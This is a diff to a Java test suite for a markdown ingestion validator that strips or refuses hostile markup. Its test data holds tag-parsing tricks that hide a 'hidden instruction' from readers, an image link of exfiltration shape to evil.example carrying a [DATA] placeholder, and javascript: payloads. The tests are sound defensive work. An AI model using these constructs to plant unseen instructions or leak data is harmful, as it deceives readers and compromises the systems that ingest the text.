@@ -14,14 +14,17 @@ import static org.junit.jupiter.api.Assertions.assertEquals;
 import static org.junit.jupiter.api.Assertions.assertFalse;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
+import de.cuioss.test.generator.Generators;
 import de.cuioss.test.generator.junit.EnableGeneratorController;
 import de.cuioss.test.generator.junit.parameterized.TypeGeneratorFactorySource;
+import java.util.ArrayList;
 import java.util.List;
 import java.util.Set;
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Test;
 import org.junit.jupiter.params.ParameterizedTest;
 import org.junit.jupiter.params.provider.FieldSource;
+import org.junit.jupiter.params.provider.ValueSource;
 
 import de.planmarshall.runtime.ingest.IngestionValidator.Context;
 import de.planmarshall.runtime.ingest.IngestionValidator.Finding;
@@ -81,7 +84,120 @@ class HostileMarkdownTest {
             new Attack("a tag-block character written as a character reference", "before &#xE0041; after",
                     "hidden_character", List.of("&#", "\uDB40\uDC41")));
 
+    /** The text that no reader of the page sees. */
+    private static final String HIDDEN = "hidden instruction";
+
+    /** Markup that looks like the end of a section around it and is none for a browser. */
+    static final List<String> NO_END_OF_A_SECTION = List.of("</details_>", "</details:x>", "<!-- </details> -->",
+            "<!-- --!><!-- </details> -->", "<? </details> ?>", "<!x </details>>", "<b title='</details>'>",
+            "<script></scriptx></details></script>", "<script></\u017Fcript></details></script>",
+            "<script><!--<script></script></details>--></script>", "<style></details></style>",
+            "<iframe></details></iframe>", "<xmp></details></xmp>", "<noembed></details></noembed>",
+            "<noframes></details></noframes>", "<textarea></details></textarea>",
+            "<table><tr><td></details></td></tr></table>", "<select></details></select>");
+
+    /** Texts a browser hides, each with the last end tag a cleaning could take for the end. */
+    static final List<String> HIDDEN_TEXTS = List.of(
+            "<!-- --!><details><!-- -->\n\n" + HIDDEN + "\n\n</details>",
+            "<!--><details><!-- -->\n\n" + HIDDEN + "\n\n</details>",
+            "<div a=b=\"><details>\">\n\n" + HIDDEN + "\n\n</details>",
+            "<div =\"><details>\">\n\n" + HIDDEN + "\n\n</details>",
+            "<div a = \"x\" b><details>\n\n" + HIDDEN + "\n\n</details>",
+            "<div title=\"\n\n" + HIDDEN + "\n\n\">",
+            "<details></ </details>\n\n" + HIDDEN + "\n\n</details>",
+            "<svg><style><p><details></style></svg>\n\n" + HIDDEN + "\n\n</details>",
+            "> <!--\n\n" + HIDDEN, "- <!--\n\n" + HIDDEN, "> <style>\n\n" + HIDDEN, "> <script>\n\n" + HIDDEN,
+            "> <div title='\n\n" + HIDDEN, "> <details\n\n" + HIDDEN,
+            "a <details>b <script></details></script>" + HIDDEN + "</details>",
+            "a <script>" + HIDDEN + "</script> b", "a <style>" + HIDDEN + "</style> b");
+
     private final IngestionValidator validator = new IngestionValidator();
+
+    @ParameterizedTest
+    @FieldSource("HIDDEN_TEXTS")
+    @DisplayName("a text a browser hides behind misread tags is not delivered")
+    void deliversNoHiddenText(String markdown) {
+        var validation = validator.validate("before\n\n" + markdown, Mode.CLEANING, null, Context.closed());
+
+        assertAll("the hidden text",
+                () -> assertFalse(validation.cleaned().contains(HIDDEN), "the hidden text is not delivered"),
+                () -> assertTrue(validation.cleaned().startsWith("before"), "the text before it is delivered"),
+                () -> assertTrue(validation.findings().stream().anyMatch(finding -> finding.detail().contains(HIDDEN)),
+                        "the hidden text is in a reported change"));
+    }
+
+    @Test
+    @DisplayName("no sequence of false ends delivers the content of a collapsed section")
+    void falseEndsEndNoSection() {
+        var joints = Generators.fixedValues("", " ", "\n", "\n\n", "\n\n> ", "\n\n- ");
+        var ends = Generators.fixedValues(NO_END_OF_A_SECTION);
+        var delivered = new ArrayList<String>();
+        for (var run = 0; run < 2000; run++) {
+            var markdown = new StringBuilder("before\n\n<details>");
+            for (var end = Generators.integers(1, 5).next(); end > 0; end--) {
+                markdown.append(joints.next()).append(ends.next());
+            }
+            markdown.append(joints.next()).append(HIDDEN).append("\n\n</details>");
+            var cleaned = validator.validate(markdown.toString(), Mode.CLEANING, null, Context.closed()).cleaned();
+            if (!"before".equals(cleaned)) {
+                delivered.add(markdown.toString());
+            }
+        }
+
+        assertEquals(List.of(), delivered, "nothing but the text before is delivered");
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {"<details><table><tr><td>x</td></tr></table></details>", "<!-- <details> -->",
+            "<details title=a open><b>x</b></details >", "<details><textarea></details></textarea>x</details>",
+            "<script>a</script>", "<DETAILS>x</Details>", "<!---->", "<details><!-- a --></details>", "<br/>"})
+    @DisplayName("markup that ends leaves the text after it")
+    void endedMarkupKeepsWhatFollows(String markup) {
+        var validation = validator.validate("before " + markup + " after", Mode.CLEANING, null, Context.closed());
+
+        assertAll("the text around the markup",
+                () -> assertEquals("before  after", validation.cleaned(), "the text on both sides is delivered"),
+                () -> assertEquals(1, validation.findings().size(), "the markup is one reported change"));
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {"[x](a.md \"&#xE0069;b\")", "[x](a&#xE0069;b.md)", "``` a&#xE0069;b\ncode\n```"})
+    @DisplayName("a character reference to a hidden character is found in a title, a destination and a fence")
+    void hiddenCharactersOutsideTheText(String markdown) {
+        var cleaning = validator.validate(markdown, Mode.CLEANING, null, Context.closed());
+        var refusing = validator.validate(markdown, Mode.REFUSING, null, Context.closed());
+
+        assertAll("the hidden character",
+                () -> assertFalse(cleaning.cleaned().contains("&#"), "the character reference is removed"),
+                () -> assertEquals(List.of(MarkdownCleaner.HIDDEN_CHARACTER),
+                        cleaning.findings().stream().map(Finding::kind).toList(), "the removal is reported"),
+                () -> assertTrue(refusing.findings().stream().map(Finding::kind)
+                        .anyMatch(MarkdownCleaner.HIDDEN_CHARACTER::equals), "refusing mode refuses the character"));
+    }
+
+    @Test
+    @DisplayName("the URL of an image is flagged in both modes, and one in a collapsed section as well")
+    void imagesAreFlagged() {
+        var image = "![x](https://evil.example/a?q=[DATA])";
+        var flags = List.of(new IngestionValidator.UrlFlag(LinkRules.FLAG_PLACEHOLDER, "https://evil.example/a?q=[DATA]"));
+
+        assertAll("the flags",
+                () -> assertEquals(flags, validator.validate(image, Mode.CLEANING, null, Context.closed()).urlFlags(),
+                        "cleaning mode flags the removed image"),
+                () -> assertEquals(flags, validator.validate(image, Mode.REFUSING, null, Context.closed()).urlFlags(),
+                        "refusing mode flags the refused image"),
+                () -> assertEquals(flags, validator.validate("a <details>" + image + "</details>", Mode.CLEANING, null,
+                        Context.closed()).urlFlags(), "an image in a removed section is flagged"));
+    }
+
+    @Test
+    @DisplayName("a neutralised link keeps a label that says more than its destination")
+    void labelAroundTheDestinationStays() {
+        var cleaned = validator.validate("[See https://e.example/x for the reason](https://e.example/x)", Mode.CLEANING,
+                null, Context.closed()).cleaned();
+
+        assertEquals("See https://e.example/x for the reason", cleaned, "the whole label is delivered as text");
+    }
 
     @ParameterizedTest(name = "{0}")
     @FieldSource("ATTACKS")
@@ -101,15 +217,18 @@ class HostileMarkdownTest {
     @Test
     @DisplayName("the same constructs inside a code span and a fence are delivered as they are")
     void keepsConstructsInsideCode() {
-        var span = "see ``<script>`x`</script> ![a [b]](http://evil/x) <!-- text`` here";
+        var span = "see ``<script>`x`</script> ![a [b]](http://evil/x) [a [b]](javascript:x) <!-- text`` here";
         var fence = "before\n\n```html\n<details><details></details>hidden</details>\n<javascript:alert(1)>\n```\n";
 
         var cleanedSpan = validator.validate(span, Mode.CLEANING, null, Context.closed());
         var cleanedFence = validator.validate(fence, Mode.CLEANING, null, Context.closed());
+        var rendered = validator.validate("a <i>b</i> " + span + "\n\n" + fence, Mode.CLEANING, null, Context.closed());
 
         assertAll("the code",
                 () -> assertEquals(span, cleanedSpan.cleaned(), "the code span is delivered unchanged"),
                 () -> assertEquals(fence, cleanedFence.cleaned(), "the fenced block is delivered unchanged"),
+                () -> assertEquals("a b " + span + "\n\n" + fence, rendered.cleaned(),
+                        "code in a changed text is rendered as it was"),
                 () -> assertTrue(cleanedSpan.findings().isEmpty(), "the code span is no reported change"),
                 () -> assertTrue(cleanedFence.findings().isEmpty(), "the fenced block is no reported change"));
     }
